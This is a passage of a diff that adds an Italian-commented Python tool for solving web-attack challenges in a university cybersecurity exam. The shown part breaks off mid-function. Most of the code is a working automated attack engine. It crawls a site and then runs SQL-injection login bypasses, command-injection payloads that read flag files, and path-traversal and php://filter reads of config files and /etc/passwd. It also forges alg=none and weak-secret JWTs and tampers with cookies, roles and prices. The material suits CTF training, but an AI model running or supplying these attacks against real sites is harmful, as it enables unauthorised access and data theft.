@@ -1,0 +1,2753 @@
+#!/usr/bin/env python3
+"""
+CySec Solver - risolutore TUI per la prova pratica di Cybersecurity P1 (Roma Tre):
+attacchi web (tipo OliCyber) + hardening di sistema.
+Zero installazione: SOLO libreria standard Python 3 (gia' presente su Debian 13).
+
+Uso:
+    ./solver                     TUI: scegli 1) attacco WEB (inserisci URL) o 2) HARDENING
+    ./solver <url>               analisi web automatica: SOLO la flag se trovata,
+                                 altrimenti un menu numerato per riprovare in modo guidato
+    ./solver harden [topic]      sezione hardening di sistema
+    ./solver <tool> <url> [...]  esecuzione diretta di un singolo tool (avanzato)
+
+In ogni sezione puoi: vedere i comandi fatti finora (t), salvare lo script bash
+consegnabile 'solve.sh' (s) ed editarlo subito dal TUI (e).
+
+Esempi:
+    ./solver                                     # TUI principale
+    ./solver http://host/                        # analisi web automatica
+    ./solver sqli   'http://host/page?id=1'      # auto-inietta nei parametri
+    ./solver lfi    'http://host/get?file=x' /etc/passwd
+    ./solver jwt    eyJ...                        # decodifica/riforgia un token
+    ./solver harden ssh                          # hardening: argomento SSH
+
+Auto-FUZZ: se l'URL non contiene il marcatore FUZZ, i tool di injection lo
+inseriscono da soli in OGNI parametro della query. Puoi comunque mettere FUZZ
+a mano (anche nei dati POST) per puntare un punto preciso.
+"""
+
+import re
+import ssl
+import sys
+import json
+import time
+import base64
+import string
+import random
+import hmac
+import html
+import zlib
+import socket
+import hashlib
+import binascii
+import threading
+import urllib.request
+import urllib.parse
+import urllib.error
+import http.cookiejar
+
+FLAG_RE = re.compile(r'(?:flag|oli|olicyber|ctf|htb|seccon|cysec)\{[^}\n]{1,200}\}', re.I)
+# rete larga per flag in formato NON standard (altro wrapper, oppure "flag: xxx"):
+_FLAG_TAG = re.compile(r'[A-Za-z0-9_]{2,15}\{[^}\s:;/<>]{3,200}\}')       # TAG{...} senza css/js
+_FLAG_LBL = re.compile(r'(?i)(?:the\s+)?flag(?:\s+is|\s+e\'?)?\s*[:=]\s*'
+                       r'["\']?([^\s"\'<>]{6,120})')                       # "flag: xxxxxx"
+SEEN = []  # (url, body) delle ultime risposte, per una scansione finale a rete larga
+
+
+def _broad_flags(text):
+    """Candidati flag anche fuori dal formato flag{...}: altri wrapper TAG{...},
+    'flag: xxx', e flag dentro blob base64. Usata solo come rete di sicurezza."""
+    out = list(FLAG_RE.findall(text)) + _FLAG_TAG.findall(text) + _FLAG_LBL.findall(text)
+    for blob in re.findall(r'[A-Za-z0-9+/]{16,}={0,2}', text):
+        try:
+            out += FLAG_RE.findall(b64d(blob).decode("utf-8", "replace"))
+        except Exception:
+            pass
+    return list(dict.fromkeys(out))
+ROT13 = str.maketrans(
+    string.ascii_lowercase + string.ascii_uppercase,
+    string.ascii_lowercase[13:] + string.ascii_lowercase[:13]
+    + string.ascii_uppercase[13:] + string.ascii_uppercase[:13],
+)
+
+_cj = http.cookiejar.CookieJar()
+# i server delle challenge usano spesso certificati self-signed: non verificare TLS
+_CTX = ssl.create_default_context()
+_CTX.check_hostname = False
+_CTX.verify_mode = ssl.CERT_NONE
+OPENER = urllib.request.build_opener(
+    urllib.request.HTTPCookieProcessor(_cj),
+    urllib.request.HTTPSHandler(context=_CTX))
+
+# ogni richiesta viene registrata come comando curl equivalente, cosi' puoi
+# rifare a mano, passo per passo, quello che il tool fa in automatico
+TRACE = []
+VERBOSE = False   # in automatico stampiamo SOLO la flag (o il menu): -v per i dettagli
+LIVE = False      # guidato: eco di OGNI richiesta (metodo, url, stato) mentre gira
+
+
+def vprint(*a, **k):
+    """print solo in modalita' verbosa (-v): tiene l'output automatico pulito."""
+    if VERBOSE:
+        print(*a, **k)
+
+
+def _curl(url, data, method, hdrs):
+    parts = ["curl", "-k", "-i"]
+    if method and method != "GET":
+        parts += ["-X", method]
+    for k, v in hdrs.items():
+        if k == "User-Agent" and v == "cysec":
+            continue  # header di default del tool, non serve a mano
+        parts += ["-H", f"'{k}: {v}'"]
+    if data:
+        body = data.decode("utf-8", "replace") if isinstance(data, bytes) else str(data)
+        parts += ["--data", f"'{body}'"]
+    parts.append(f"'{url}'")
+    return " ".join(parts)
+
+
+def dump_trace():
+    """Mostra i comandi (curl/shell) fatti finora. NON azzera: cosi' subito dopo
+    puoi salvarli o editarli."""
+    if not TRACE:
+        print("  (nessun comando ancora: fai prima un'analisi/attacco)")
+        return
+    print(f"\n-- Comandi eseguiti finora ({len(TRACE)}, copia-incolla) --")
+    for note, cmd in TRACE:
+        print(f"  # {note}")
+        print(f"  {cmd}")
+
+
+def save_script(path="solve.sh"):
+    """Scrive i comandi fatti finora in uno script bash consegnabile all'esame."""
+    if not TRACE:
+        print("  (nessun comando ancora: fai prima un'analisi/attacco)")
+        return
+    with open(path, "w") as f:
+        f.write("#!/bin/bash\n# soluzione generata da solver: riproduce i passi fatti\n"
+                "set -x\n\n")
+        for note, cmd in TRACE:
+            f.write(f"# {note}\n{cmd}\n\n")
+    import os
+    os.chmod(path, 0o755)
+    print(f"  [ok] scritto ./{path} ({len(TRACE)} comandi) — pronto da consegnare")
+
+
+def edit_script(path="solve.sh"):
+    """Apre lo script consegnabile in un editor dal TUI (salvandolo prima se serve)."""
+    import os
+    import shutil
+    import subprocess
+    if not os.path.exists(path):
+        save_script(path)
+        if not os.path.exists(path):
+            return
+    ed = os.environ.get("EDITOR") or next(
+        (e for e in ("nano", "vim", "vi") if shutil.which(e)), None)
+    if not ed:
+        print(f"  (nessun editor trovato: apri ./{path} a mano)")
+        return
+    print(f"  apro ./{path} in {ed}  (salva ed esci per tornare al menu)")
+    try:
+        subprocess.call([ed, path])
+    except Exception as e:
+        print(f"  (impossibile aprire l'editor: {e})")
+
+
+def _cookie_header(repl_name=None, repl_val=None):
+    """Stringa Cookie con tutti i cookie correnti, uno eventualmente sostituito."""
+    return "; ".join(f"{c.name}={repl_val if c.name == repl_name else c.value}"
+                     for c in _cj)
+
+
+def _forge_variants(val):
+    """Valori 'elevati' per un cookie, sia in chiaro sia in base64.
+
+    Sostituisce solo token interi (word boundary) per non scambiare uno '0'
+    dentro un ID di sessione casuale per un booleano da ribaltare.
+    """
+    pairs = [("false", "true"), ("False", "True"), ("no", "yes"),
+             ("guest", "admin"), ("user", "admin"), ("utente", "admin")]
+
+    def variants(s):
+        out = []
+        for a, b in pairs:
+            ns = re.sub(r'(?<![A-Za-z0-9])' + re.escape(a) + r'(?![A-Za-z0-9])', b, s)
+            if ns != s:
+                out.append(ns)
+        if s.strip() in ("0", "false", "False"):  # valore booleano/intero secco
+            out.append("1")
+        return out
+
+    out = list(variants(val))
+    try:
+        dec = b64d(val).decode("utf-8")
+    except Exception:
+        dec = ""
+    if dec and dec.isprintable() and dec != val:
+        for v in variants(dec):
+            out.append(base64.b64encode(v.encode()).decode())
+    return list(dict.fromkeys(out))
+
+
+INJ_PAYLOADS = [
+    "' OR '1'='1", "' OR 1=1-- -", "admin'-- -",       # SQLi bypass
+    ";id", "|id",                                        # command injection
+    "../../../../../../../../etc/passwd",                # path traversal
+    "php://filter/convert.base64-encode/resource=index.php",
+]
+
+
+_SHOWN = set()  # flag gia' stampate (dedup globale tra tutte le tecniche)
+
+
+def _grab(got):
+    """Ritorna una funzione che cerca flag in un testo e le stampa una sola volta."""
+    def grab(text, label):
+        for x in set(FLAG_RE.findall(text)):
+            got.add(x)
+            if x not in _SHOWN:
+                _SHOWN.add(x)
+                print(f"  [FLAG] {x}   (via {label})")
+    return grab
+
+
+def _scan_resp(grab, body, headers, label):
+    """Scansiona corpo e header SEPARATI (unirli farebbe agganciare un 'flag{'
+    del corpo a una '}' del dict header -> falso positivo)."""
+    grab(body or "", label)
+    if hasattr(headers, "items"):
+        grab(" ".join(f"{k}: {v}" for k, v in headers.items()), label)
+
+
+# ============================================================================
+# MOTORE GENERALE: discovery (crawl) -> inventario input -> attacchi per tecnica
+# Non ci sono euristiche per singola challenge: ogni tecnica agisce in modo
+# uniforme su TUTTI gli input controllabili scoperti.
+# ============================================================================
+
+_SKIP_EXT = re.compile(r'\.(png|jpe?g|gif|svg|ico|woff2?|ttf|map|pdf|zip|mp4|webp)$', re.I)
+_SESS_CK = re.compile(r'(?i)^(phpsessid|session|sess|sid|csrf|xsrf|_ga|_gid)$')
+
+
+def _fetch_nr(u):
+    """GET senza seguire i redirect -> (code, headers, body). Serve a leggere la
+    flag mostrata PRIMA di un 302 e a vedere l'header Location."""
+    try:
+        req = urllib.request.Request(u, headers={"User-Agent": "cysec"})
+        try:
+            r = _NOREDIR.open(req, timeout=15)
+            return r.status, dict(r.headers), r.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            return e.code, dict(e.headers), e.read().decode("utf-8", "replace")
+    except Exception as e:
+        return None, {}, str(e)
+
+
+def _fragments(text):
+    """Pezzi di flag disseminati: 'parte della flag: \"...\"' e flag{.../...}."""
+    out = []
+    for m in re.finditer(r'(?i)parte della flag[^\n"\']*["\']([^"\'\n]+)["\']', text):
+        out.append(m.group(1).strip())
+    for m in re.finditer(r'["\'](flag\{[^"\'\n}]*|[A-Za-z0-9_]{2,}\})["\']', text):
+        out.append(m.group(1).strip())
+    return out
+
+
+def _assemble_flag(frags):
+    """Flag spezzata in piu' pezzi (es. Sito vuoto): se concatenando i frammenti
+    esce un flag{...} completo, lo ricompone da solo."""
+    if not any(f.startswith("flag{") for f in frags):
+        return None
+    m = re.search(r'(?:flag|oli|ctf|cysec)\{[^{}\n]{1,200}\}', "".join(frags), re.I)
+    return m.group(0) if m else None
+
+
+def _js_hits(text):
+    """Segreti/chiavi/cifrati dentro il JS (per le challenge lato client)."""
+    hits = [("flag", f) for f in set(FLAG_RE.findall(text))]
+    for m in re.finditer(r'(?i)\b(\w*(?:s[3e]?cr[3e]?[7t]|secret|passw|api[_-]?key'
+                         r'|token|flag|aes|key)\w*)\s*[:=]\s*[\'"]([^\'"]{3,80})[\'"]', text):
+        hits.append((m.group(1), m.group(2)))
+    for blob in dict.fromkeys(re.findall(r'[\'"]([A-Za-z0-9+/]{16,}={0,2})[\'"]', text)):
+        hits.append(("blob base64?", blob))
+    return hits[:10]
+
+
+def elevate(value):
+    """Valori 'elevati' generici per un input controllato dal client:
+    booleani ribaltati, ruoli -> admin, numeri -> massimo, varianti in base64."""
+    v = value or ""
+    out = list(_forge_variants(v))                 # false->true, user->admin, +base64
+    if re.fullmatch(r'\d+', v):                     # contatori/prezzi/punteggi/indici
+        out += ["0", "-1", "-2", "-3", "99999999", "2147483647", str(int(v) + 1)]
+    if len(v) <= 6:                                 # vuoto/corto: valori tipici vincenti
+        out += ["admin", "true", "1", "99999999"]
+    return list(dict.fromkeys(x for x in out if x != v))
+
+
+def crawl(start, depth=2, cap=25):
+    """Discovery generale: visita le risorse same-origin (link, src, action,
+    robots.txt e i suoi path, destinazioni dei 3xx) SENZA seguire i redirect, e
+    scansiona ogni corpo+header per flag e frammenti. -> (pages, flags, frags)."""
+    host = urllib.parse.urlsplit(start).netloc
+    base = start if start.endswith("/") else start.rsplit("/", 1)[0] + "/"
+    robots = urllib.parse.urljoin(base, "robots.txt")
+    seen, pages, frags = set(), [], []
+    flags = set()
+    grab = _grab(flags)
+    queue = [(start, 0), (robots, 1)]
+    while queue and len(pages) < cap:
+        u, d = queue.pop(0)
+        if u in seen or _SKIP_EXT.search(u):
+            continue
+        seen.add(u)
+        code, hh, bb = _fetch_nr(u)
+        if code is None:
+            continue
+        pages.append({"url": u, "status": code, "headers": hh, "body": bb})
+        _scan_resp(grab, bb, hh, u)
+        frags += _fragments(bb)
+        if d >= depth:
+            continue
+        nxt = []
+        if u == robots:
+            nxt += re.findall(r'(?im)^\s*(?:Disallow|Allow|Sitemap)\s*:\s*(\S+)', bb)
+        nxt += re.findall(r'(?:href|src|action)=["\']([^"\'#]+)["\']', bb, re.I)
+        loc = hh.get("Location")
+        if loc:
+            nxt.append(loc)
+        for m in nxt:
+            nu = urllib.parse.urljoin(u, m)
+            if urllib.parse.urlsplit(nu).netloc == host and nu not in seen:
+                queue.append((nu, d + 1))
+    frags = list(dict.fromkeys(frags))
+    frags.sort(key=lambda f: 0 if f.startswith("flag{") else (2 if f.endswith("}") else 1))
+    return pages, flags, frags
+
+
+def _attr(tag, name):
+    """Valore di un attributo HTML, con o senza apici (name="x" / name='x' / name=x)."""
+    m = re.search(name + r'''\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s>]+))''', tag, re.I)
+    return next((g for g in m.groups() if g is not None), None) if m else None
+
+
+def inventory(pages):
+    """Censisce tutti gli input controllabili trovati nel crawl:
+    cookie (dal server e dal JS), parametri di query, campi dei form."""
+    cookies = [(c.name, c.value or "") for c in _cj]
+    cnames = {n for n, _ in cookies}
+    host = urllib.parse.urlsplit(pages[0]["url"]).netloc  # resta same-origin: mai attaccare terzi
+    jsck, params, forms, bigjs = set(), {}, [], ""
+    for p in pages:
+        b, pu = p["body"], urllib.parse.urlsplit(p["url"])
+        for n in re.findall(r'document\.cookie\s*=\s*["\']?(\w+)=', b):
+            jsck.add(n)
+        if p["url"].endswith(".js"):
+            bigjs += " " + b
+        urls = [p["url"]] + [urllib.parse.urljoin(p["url"], m)
+                             for m in re.findall(r'(?:href|action)=["\']([^"\']*\?[^"\'#]+)["\']', b, re.I)]
+        for u in urls:
+            s = urllib.parse.urlsplit(u)
+            if s.netloc and s.netloc != host:
+                continue  # URL esterno (es. CDN/Google Fonts): non e' la challenge
+            for k, v in urllib.parse.parse_qsl(s.query):
+                params[(s._replace(query="", fragment="").geturl(), k)] = v
+        raw = re.findall(r'<form\b[^>]*>', b, re.I)
+        inner = re.findall(r'<form\b[^>]*>(.*?)</form>', b, re.I | re.S)
+        for tag, inr in zip(raw, inner):
+            ar = _attr(tag, "action")
+            action = urllib.parse.urljoin(p["url"], ar) if ar else p["url"]
+            if urllib.parse.urlsplit(action).netloc not in ("", host):
+                continue  # form che invia a un terzo: ignora
+            method = (_attr(tag, "method") or "GET").upper()  # default HTML: GET
+            fields = []
+            for inp in re.findall(r'<(?:input|textarea|select|button)\b[^>]*>', inr, re.I):
+                nm = _attr(inp, "name")
+                if not nm:
+                    continue
+                # <button> senza type e' un submit: va inviato (isset($_POST['login']))
+                dft = "submit" if inp[1:7].lower() == "button" else "text"
+                fields.append((nm, (_attr(inp, "type") or dft).lower(),
+                               _attr(inp, "value") or ""))
+            if fields:
+                forms.append({"action": action, "method": method, "fields": fields})
+        _js_endpoints(b, p["url"], host, params, forms)   # fetch/$.post/XHR dentro il JS
+    # dedup form per (action, method, campi)
+    seen_f, uniq = set(), []
+    for f in forms:
+        # include i valori hidden: 3 "buy" con id/costo diversi sono form diversi
+        key = (f["action"], f["method"],
+               tuple((n, v if ty == "hidden" else ty) for n, ty, v in f["fields"]))
+        if key not in seen_f:
+            seen_f.add(key)
+            uniq.append(f)
+    return {"cookies": cookies, "jsck": [n for n in sorted(jsck) if n not in cnames],
+            "params": params, "forms": uniq, "jshits": _js_hits(bigjs) if bigjs else []}
+
+
+def _js_endpoints(body, page_url, host, params, forms):
+    """Estrae endpoint chiamati da JS/HTML (fetch, $.post/$.get/$.ajax, XHR.open) coi
+    nomi dei parametri: molte challenge nascondono la vera API nel .js (es. TIMP ->
+    POST /handler.php {cmd}). Li aggiunge come form POST o come parametri GET."""
+    pats = [
+        r'''\.(?:post|get)\(\s*["']([^"']+)["']\s*,\s*\{([^}]*)\}''',      # $.post('/x',{k:v})
+        r'''url\s*:\s*["']([^"']+)["'][^}]*?data\s*:\s*\{([^}]*)\}''',       # $.ajax({url,data})
+        r'''fetch\(\s*["']([^"']+)["'][^)]*?body\s*:\s*[^{]*\{([^}]*)\}''',  # fetch(url,{body})
+    ]
+    found = {}
+    for pat in pats:
+        for u, blob in re.findall(pat, body, re.I | re.S):
+            keys = re.findall(r'["\']?(\w+)["\']?\s*:', blob)
+            found.setdefault(u, []).extend(keys)
+    for u in re.findall(r'''(?:fetch|\.open)\(\s*(?:["'][A-Z]+["']\s*,\s*)?["']([^"']+)["']''',
+                        body, re.I):          # endpoint senza corpo esplicito
+        found.setdefault(u, [])
+    for u, keys in found.items():
+        full = urllib.parse.urljoin(page_url, u)
+        s = urllib.parse.urlsplit(full)
+        if s.netloc and s.netloc != host:
+            continue
+        base = s._replace(query="", fragment="").geturl()
+        keys = list(dict.fromkeys(k for k in keys if k.isidentifier()))
+        if keys:                               # endpoint con parametri -> form POST attaccabile
+            forms.append({"action": base, "method": "POST",
+                          "fields": [(k, "text", "") for k in keys]})
+        for k, v in urllib.parse.parse_qsl(s.query):
+            params[(base, k)] = v
+
+
+_SKIP_FIELD = {"hidden", "submit", "button", "file", "image", "reset"}
+
+
+def _submit(form, data, note):
+    """Invia un form rispettando il metodo: GET -> query string, POST -> body."""
+    if form["method"] == "GET":
+        sep = "&" if "?" in form["action"] else "?"
+        return http(form["action"] + sep + urllib.parse.urlencode(data), note=note)
+    return http(form["action"], data=data, note=note)
+
+
+def attack_elevate(start, inv, got):
+    """Broken access control: eleva OGNI input controllato (cookie, parametri,
+    campi form) e rimanda, cercando la flag."""
+    grab = _grab(got)
+    names = [n for n, _ in inv["cookies"] if not _SESS_CK.match(n)] + list(inv["jsck"])
+    for name in names:
+        cur = next((v for n, v in inv["cookies"] if n == name), "")
+        for nv in elevate(cur):
+            other = "; ".join(f"{n}={v}" for n, v in inv["cookies"] if n != name)
+            ck = (other + "; " if other else "") + f"{name}={nv}"
+            _, hh, bb, _ = http(start, headers={"Cookie": ck}, note=f"cookie {name}={nv}")
+            _scan_resp(grab, bb, hh, f"cookie {name}={nv}")
+            if got:
+                return got
+    for (bu, k), v in list(inv["params"].items()):
+        for nv in elevate(v):
+            u = bu + "?" + urllib.parse.urlencode({k: nv})
+            _, hh, bb, _ = http(u, note=f"param {k}={nv}")
+            _scan_resp(grab, bb, hh, f"param {k}={nv}")
+            if got:
+                return got
+    tamper = {"submit", "button", "file", "image", "reset"}  # NON hidden: e' tamperabile
+    for f in inv["forms"]:
+        base_data = {n: val for n, _, val in f["fields"]}  # tiene gli altri al loro valore
+        for (n, ty, val) in f["fields"]:
+            if ty in tamper or ty == "password":
+                continue
+            for nv in elevate(val):
+                _, hh, bb, _ = _submit(f, dict(base_data, **{n: nv}), f"form {n}={nv}")
+                _scan_resp(grab, bb, hh, f"form {n}={nv}")
+                if got:
+                    return got
+    return got
+
+
+SQLI_PAYLOADS = ["admin'-- -", "admin'#", "admin' OR '1'='1", "' OR '1'='1'-- -",
+                 "' OR 1=1-- -", "' OR 1=1#", "') OR ('1'='1'-- -", "admin') -- -",
+                 'admin"-- -', '" OR "1"="1', '" OR 1=1-- -', "' OR '1'='1' LIMIT 1-- -"]
+
+_FAIL_RE = re.compile(r'(?i)invalid|incorrect|wrong|errat|sbagliat|non\s+valid|'
+                      r'nessun|failed|fallit|denied|negat|riprova|try again|'
+                      r'credenziali|unauthorized|login\.(?:php|html)')
+
+
+def _is_fail(body):
+    """Euristica: la risposta sembra un login fallito / messaggio d'errore."""
+    return bool(_FAIL_RE.search(body or ""))
+
+
+def _harvest_authed(start, body, action, grab, got):
+    """Dopo un accesso riuscito raccoglie e scansiona le pagine riservate: link
+    della landing + path classici. La flag spesso e' li' (profilo/dashboard)."""
+    host = urllib.parse.urlsplit(start).netloc
+    links = list(dict.fromkeys(re.findall(r'(?:href|src)=["\']?([^"\'>\s]+)', body or "")))
+    common = ["", "index.php", "home.php", "profile.php", "dashboard.php",
+              "admin.php", "flag.php", "flag", "secret.php", "user.php", "account.php",
+              "cart.php", "buy_list.php", "checkout.php", "sell.php", "orders.php"]
+    for href in links[:8] + common:
+        u = urllib.parse.urljoin(start if href in common else action, href)
+        if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
+            continue
+        _, h2, b2, _ = http(u, note=f"post-login {href or '/'}")
+        _scan_resp(grab, b2, h2, f"post-login {href or '/'}")
+        if got:
+            return True
+    return False
+
+
+def attack_sqli(start, inv, got):
+    """SQL injection su OGNI campo di form (incl. password e campo singolo) e su
+    ogni parametro. Riconosce il login AVVENUTO (risposta non d'errore, diversa
+    dalla baseline) e raccoglie le pagine riservate; la flag e' spesso dopo il login."""
+    grab = _grab(got)
+    for f in inv["forms"]:
+        base = {n: val for n, _, val in f["fields"]}
+        targets = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD]
+        if not targets:
+            continue
+        _, _, bl, _ = _submit(f, dict(base, **{t: "zzqx" + t for t in targets}), "baseline")
+        bl_fail, bl_len, harvested = _is_fail(bl), len(bl or ""), False
+        combos = [[t] for t in targets]                       # un campo alla volta
+        if len(targets) >= 2:
+            combos.append(targets)                            # tutti i campi insieme
+        for p in SQLI_PAYLOADS:
+            for combo in combos:
+                data = dict(base, **{t: p for t in combo})
+                lab = "all" if len(combo) > 1 else combo[0]
+                _, hh, bb, _ = _submit(f, data, f"sqli {lab}={p}")
+                _scan_resp(grab, bb, hh, f"sqli {lab}={p}")
+                if got:
+                    return got
+                if not harvested and bl_fail and not _is_fail(bb) and len(bb or "") != bl_len:
+                    harvested = True   # una sola raccolta per form, per non rallentare
+                    vprint(f"  [+] login forse superato (sqli {lab}={p}): cerco la flag nelle aree riservate")
+                    if _harvest_authed(start, bb, f["action"], grab, got):
+                        return got
+    for (bu, k), v in list(inv["params"].items()):
+        for p in SQLI_PAYLOADS:
+            u = bu + "?" + urllib.parse.urlencode({k: p})
+            _, hh, bb, _ = http(u, note=f"sqli {k}={p}")
+            _scan_resp(grab, bb, hh, f"sqli {k}={p}")
+            if got:
+                return got
+    return got
+
+
+_LFI_SRC = ("index.php", "config.php", "configuration.php", "config.inc.php",
+            "db.php", "database.php", "settings.php", "flag.php", "secret.php",
+            "admin.php", "includes/config.php", "../config.php")
+_LFI_RAW = ("/etc/passwd", "flag", "flag.txt", "flag.php", "/flag", "/flag.txt",
+            "/var/www/html/flag.txt", "/home/ctf/flag.txt")
+_FILEISH = re.compile(r'(?i)(file|page|tem[ap]|theme|path|include|^inc$|^doc|view|'
+                      r'style|template|load|read|^dir$|download|^src$|conf|^lang$|^p$|^f$)')
+
+
+def _b64_decode_hits(grab, bb, label, got):
+    """Scala il testo per blob base64 e, se decodificano a sorgente/flag, li grab-a."""
+    grab(bb or "", label)
+    for m in re.findall(r'[A-Za-z0-9+/]{40,}={0,2}', bb or ""):
+        try:
+            dec = base64.b64decode(m + "===").decode("utf-8", "replace")
+        except Exception:
+            continue
+        if "<?" in dec or "flag" in dec.lower() or ("=" in dec and ";" in dec):
+            print(f"  [+] {label}: sorgente letto via php://filter (decodificato)")
+            grab(dec, label + " [b64->src]")
+        if got:
+            return
+
+
+def attack_lfi(start, inv, got):
+    """LFI / file disclosure GENERALE: su ogni parametro che sembra un nome di file
+    (ha un'estensione o si chiama file/page/tema/path/...), legge i SORGENTI via
+    php://filter (base64 -> decodifica, cerca la flag nel codice) e i file sensibili
+    via path traversal a varie profondita'. Se il valore ha un'estensione, la
+    ri-appende ai payload per passare i filtri 'deve contenere .ext' (es. .css)."""
+    grab = _grab(got)
+    budget = [220]                                   # tetto richieste, per non impiccarsi
+    for (bu, k), v in list(inv["params"].items()):
+        extm = re.search(r'(\.[A-Za-z0-9]{1,5})$', v or "")
+        ext = extm.group(1) if extm else ""
+        if not ext and not _FILEISH.search(k):
+            continue                                 # non sembra un punto di inclusione file
+        def shoot(pay, note):
+            if budget[0] <= 0:
+                return True
+            budget[0] -= 1
+            u = bu + "?" + urllib.parse.urlencode({k: pay})
+            _, _, bb, _ = http(u, note=note, timeout=8)
+            _b64_decode_hits(grab, bb, note, got)
+            return bool(got)
+        for f in _LFI_SRC:                           # sorgenti PHP (php://filter)
+            for res in dict.fromkeys([f, f + ext] if ext else [f]):
+                if shoot("php://filter/convert.base64-encode/resource=" + res,
+                         f"lfi php://filter {res}"):
+                    return got
+        for f in _LFI_RAW:                           # file sensibili via traversal
+            tail = f.lstrip("/")
+            for depth in range(0, 8):
+                cands = [("../" * depth) + tail]
+                if f.startswith("/") and depth == 0:
+                    cands.append(f)                  # anche assoluto
+                if ext:
+                    # filtro "deve contenere .ext": il bersaglio spesso HA quell'estensione
+                    cands.append(("../" * depth) + re.sub(r'\.[^./]+$', '', tail) + ext)
+                    cands.append(("../" * depth) + tail + "%00" + ext)  # vecchi PHP
+                for pay in dict.fromkeys(cands):
+                    if shoot(pay, f"lfi {pay[:34]}"):
+                        return got
+        if budget[0] <= 0:
+            break
+    return got
+
+
+_CMDI_FIELD = re.compile(r'(?i)(cmd|command|exec|cmdline|run|query|^q$|search|host|'
+                         r'ip|ping|dns|addr|url|target|domain|shell|term)')
+_CMDI_PAYLOADS = [
+    "cat /flag.txt", "cat /flag", "cat flag.txt",          # diretto
+    ";cat /flag.txt", "|cat /flag.txt", "$(cat /flag.txt)",  # concatenazione shell
+    "cat\t/flag.txt",                                      # TAB se lo spazio e' filtrato
+    "cat\t/fl'a'g.txt",                                    # quote-removal se 'flag' e' filtrata
+]
+
+
+def attack_inject(inv, got):
+    """Command injection su parametri di query E su campi di form tipo cmd/host/ip.
+    Prova a leggere /flag con payload diretti e bypass (TAB per lo spazio, quote-removal
+    per la parola 'flag'). (LFI/file -> attack_lfi.)"""
+    grab = _grab(got)
+    for (bu, k), v in list(inv["params"].items()):
+        for pay in INJ_PAYLOADS:
+            u = bu + "?" + urllib.parse.urlencode({k: pay})
+            _, _, bb, _ = http(u, note=f"inj {k}={pay[:20]}")
+            if "root:" in bb and ":0:0:" in bb:
+                vprint(f"  [!] {k}={pay} -> /etc/passwd leggibile (LFI)")
+            grab(bb, f"inj {k}")
+            if got:
+                return got
+    for f in inv["forms"]:                       # command injection sui campi POST/GET
+        tgt = [n for n, ty, _ in f["fields"]
+               if ty not in _SKIP_FIELD and _CMDI_FIELD.search(n)]
+        for k in tgt:
+            for pay in _CMDI_PAYLOADS:
+                data = {n: (pay if n == k else v) for n, ty, v in f["fields"]
+                        if ty not in ("submit", "button", "reset", "image", "file")}
+                _, _, bb, _ = _submit(f, data, note=f"cmdi {k}={pay[:14]}")
+                grab(bb or "", f"cmdi {k}")
+                if got:
+                    return got
+    return got
+
+
+def attack_jwt(start, got):
+    """Cookie-JWT: forgia alg=none con i claim elevati."""
+    grab = _grab(got)
+    for c in list(_cj):
+        v = c.value or ""
+        if not (v.startswith("eyJ") and v.count(".") >= 2):
+            continue
+        try:
+            payload = json.loads(b64d(v.split(".")[1]))
+        except Exception:
+            continue
+        for k in list(payload):
+            if k in ("admin", "isAdmin", "is_admin"):
+                payload[k] = True
+            elif k in ("role", "user", "sub"):
+                payload[k] = "admin"
+        body = _b64url(json.dumps(payload, separators=(",", ":")).encode())
+        forged = _b64url(b'{"alg":"none","typ":"JWT"}') + "." + body + "."
+        _, _, jb, _ = http(start, headers={"Cookie": _cookie_header(c.name, forged)},
+                           note=f"JWT alg=none: {c.name}")
+        grab(jb, f"jwt none {c.name}")
+        if got:
+            return got
+        # HS256 a chiave debole: rifirma con una piccola lista di segreti comuni
+        # (+ l'host). Tipologia: Admin's secret.
+        head = _b64url(b'{"alg":"HS256","typ":"JWT"}')
+        for sec in list(_JWT_SECRETS) + [urllib.parse.urlsplit(start).hostname or ""]:
+            if not sec:
+                continue
+            sig = _b64url(hmac.new(sec.encode(), (head + "." + body).encode(),
+                                   "sha256").digest())
+            tok = head + "." + body + "." + sig
+            _, _, jb, _ = http(start, headers={"Cookie": _cookie_header(c.name, tok)},
+                               note=f"JWT HS256 '{sec}': {c.name}")
+            grab(jb, f"jwt HS256 {c.name}")
+            if got:
+                return got
+    return got
+
+
+_JWT_SECRETS = ("secret", "password", "key", "admin", "changeme", "jwt", "123456",
+                "s3cr3t", "supersecret", "token", "flag", "secretkey", "private")
+
+
+def attack_pin(start, inv, got):
+    """PIN/codice corto verificato con l'operatore 'in' (sottostringa): invia TUTTI
+    i codici concatenati, cosi' uno qualsiasi combacia. Tipologia: Pincode.
+    Scatta solo su form con UN solo campo (testo/numero), come ultima risorsa."""
+    grab = _grab(got)
+    for f in inv["forms"]:
+        txt = [n for n, ty, _ in f["fields"]
+               if ty in ("text", "password", "tel", "number", "search", "")]
+        if len(txt) != 1:
+            continue
+        n = txt[0]
+        base = {fn: fv for fn, _, fv in f["fields"]}
+        for L in (4, 5):                       # 4 cifre (classico), poi 5
+            allcodes = "".join("%0*d" % (L, i) for i in range(10 ** L))
+            _, hh, bb, _ = _submit(f, dict(base, **{n: allcodes}), f"pin-all {L} cifre")
+            _scan_resp(grab, bb, hh, f"pin-all {L}")
+            if got:
+                return got
+    return got
+
+
+_ADMIN_KEYS = ("is_admin", "isadmin", "admin", "is_staff", "superuser")
+_ROLE_KEYS = ("role", "ruolo", "type", "tipo", "group", "gruppo", "level", "perm")
+_PRICE_KEYS = ("price", "prezzo", "cost", "costo", "amount", "importo", "total", "totale",
+               "sconto", "discount")                      # da abbassare (1, non 0: spesso >0)
+_RICH_KEYS = ("saldo", "balance", "credit", "credito", "money", "wallet",
+              "punti", "points", "coin", "gold")           # da alzare
+
+
+def _tamper_json(o):
+    """Modifica un oggetto JSON verso privilegi/prezzi vantaggiosi: admin->1,
+    ruolo->admin, prezzi/saldi->0, booleani->true. Usato sui cookie base64/JSON."""
+    if isinstance(o, dict):
+        for k, v in list(o.items()):
+            kl = str(k).lower()
+            if any(s in kl for s in _ADMIN_KEYS):
+                o[k] = 1
+            elif any(kl == s or s in kl for s in _ROLE_KEYS):
+                o[k] = "admin"
+            elif any(s in kl for s in ("qty", "quant")):
+                o[k] = 1
+            elif any(s in kl for s in _PRICE_KEYS):
+                o[k] = 1
+            elif any(s in kl for s in _RICH_KEYS):
+                o[k] = 999999
+            elif isinstance(v, (dict, list)):
+                _tamper_json(v)
+            elif isinstance(v, bool):
+                o[k] = True
